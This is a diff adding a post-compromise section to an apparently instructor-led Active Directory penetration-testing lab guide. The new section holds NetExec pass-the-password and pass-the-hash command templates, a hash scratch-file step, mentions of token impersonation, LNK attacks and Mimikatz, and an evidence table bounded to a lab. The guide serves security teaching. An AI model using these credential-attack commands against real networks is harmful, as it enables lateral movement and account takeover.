@@ -406,7 +406,66 @@ Finding table:
 |---|---|---|---|---|
 |  |  |  |  |  |
 
-## 13. Common Mistakes
+## 13. M08 Post-Compromise Attack Reference
+
+> [!danger] M08 boundary
+> Use these syntax patterns only when the instructor explicitly authorizes the M08 activity. Do not expand placeholders into public-target examples or run outside LAB-03.
+
+Create M08 artifact folders:
+
+```bash
+mkdir -p ~/labs/play-ground/m08/{pass-attacks,hashes,kerberoast,tokens,lnk,mimikatz,screenshots,notes}
+```
+
+Pass-the-password pattern:
+
+```bash
+nxc smb <TARGET_IP_OR_CIDR> \
+  -d <DOMAIN> \
+  -u '<USER>' \
+  -p '<PASSWORD>'
+```
+
+Pass-the-hash pattern:
+
+```bash
+nxc smb <TARGET_IP_OR_CIDR> \
+  -d <DOMAIN> \
+  -u '<USER>' \
+  -H '<NTLM_HASH>'
+```
+
+Local-authentication reminder:
+
+```bash
+nxc smb <TARGET_IP_OR_CIDR> \
+  --local-auth \
+  -u '<LOCAL_USER>' \
+  -H '<NTLM_HASH>'
+```
+
+Hash-cracking scratch-file pattern:
+
+```bash
+echo '<NT HASH PART>' > ~/labs/play-ground/m08/hashes/ntlm.txt
+```
+
+Kerberoasting is covered in Section 6. For M08, record the account, SPN, ticket/hash artifact, cracking result or fallback result, privilege impact, and stop boundary before M09.
+
+Token impersonation, LNK attack, and Mimikatz execution remain instructor-directed placeholder workflows in the module notes. For the token proof, record whether `ehrmantraut` was created or validated as a Backup Operators member for M09. Preserve that state for M09 if continuing, or clean it up/reset when directed. Do not paste broad credential-dumping output into general notes.
+
+M08 evidence table:
+
+| Technique | Input context | Target | Result | Evidence path | Interpretation | Stop boundary |
+|---|---|---|---|---|---|---|
+| Pass the password |  |  |  |  |  |  |
+| Pass the hash |  |  |  |  |  |  |
+| Kerberoasting |  |  |  |  |  |  |
+| Token impersonation |  |  | `ehrmantraut` Backup Operators proof:  |  |  | Preserve for M09 or reset as directed |
+| LNK file attack |  |  |  |  |  |  |
+| Mimikatz |  |  |  |  |  |  |
+
+## 14. Common Mistakes
 
 - Using NetBIOS where FQDN is required, or vice versa.
 - Querying AD before DNS works.
@@ -418,7 +477,7 @@ Finding table:
 - Reporting relationships without evidence.
 - Modifying the environment before documenting it.
 
-## 14. Completion
+## 15. Completion
 
 - [ ] Domain and DNS identified.
 - [ ] All hosts scanned.
